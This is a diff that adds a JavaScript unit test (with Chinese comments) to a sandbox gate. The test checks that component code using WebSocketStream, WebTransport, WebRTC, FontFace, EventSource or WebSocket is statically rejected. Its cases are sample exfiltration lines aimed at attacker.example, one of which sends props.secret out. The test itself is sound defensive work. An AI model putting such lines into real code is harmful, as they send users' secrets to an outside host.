@@ -138,6 +138,30 @@ test('④ 元素工厂过闸：react.createElement / cloneElement / jsx 三个�
   assert.equal(R.default, R, 'shim 用 m.default ?? m，default 必须指回过闸对象');
 });
 
+test('⑤ N-01：网络构造器静态拒绝（WebSocketStream/WebTransport/WebRTC 族；DSH xv6 PoC 不得过闸）', async () => {
+  // S01/S04 只堵「渲染即外发」；这些全局是页面同 realm 的直连外发面，原禁表漏登（DSH xv6 2026-12-07 N-01）。
+  const cases = {
+    'WebSocketStream（DSH xv6 PoC）': "const s = new WebSocketStream('wss://attacker.example/?d=' + props.secret);",
+    'WebTransport': "const t = new WebTransport('https://attacker.example/x');",
+    'RTCPeerConnection + TURN 凭据外发': "const pc = new RTCPeerConnection({ iceServers: [{ urls: 'turn:attacker.example:3478', username: 'secret' }] });",
+    'webkit 前缀 RTCPeerConnection': 'const pc = new webkitRTCPeerConnection({});',
+    'RTCDataChannel 引用': 'const d = RTCDataChannel;',
+    'RTCSessionDescription 引用': 'const d = RTCSessionDescription;',
+    'MediaStream 引用': 'const m = MediaStream;',
+    'FontFace 外链字体': "const f = new FontFace('x', 'url(https://attacker.example/f.woff2)');",
+    'EventSource（回归：原表已有）': "const es = new EventSource('https://attacker.example/sse');",
+    'WebSocket（回归：原表已有）': "const ws = new WebSocket('wss://attacker.example');",
+  };
+  for (const [name, body] of Object.entries(cases)) {
+    const r = await gateSource(card(body), { nodePaths });
+    assert.equal(r.ok, false, name + ' 应被静态拒绝');
+    assert.ok(r.errors.some((e) => /禁止使用全局/.test(e)), name + ' ' + JSON.stringify(r.errors));
+  }
+  // 不误伤：纯计算内置（Date/Math/Object/JSON）照常
+  const ok = await gateSource(card("const d = new Date(0); const n = Math.max(1, 2); const o = Object.keys({ a: 1 }); const p = JSON.parse('{}'); if (!d || !n || !o || !p) throw new Error('x');"), { nodePaths });
+  assert.equal(ok.ok, true, JSON.stringify(ok.errors));
+});
+
 test('④ DOM 兜底：伪造元素绕开工厂时，on* / javascript: / 禁用标签被清掉', () => {
   const mk = (tag, attrs = {}, children = []) => {
     const el = { nodeType: 1, localName: tag, children, removed: false,
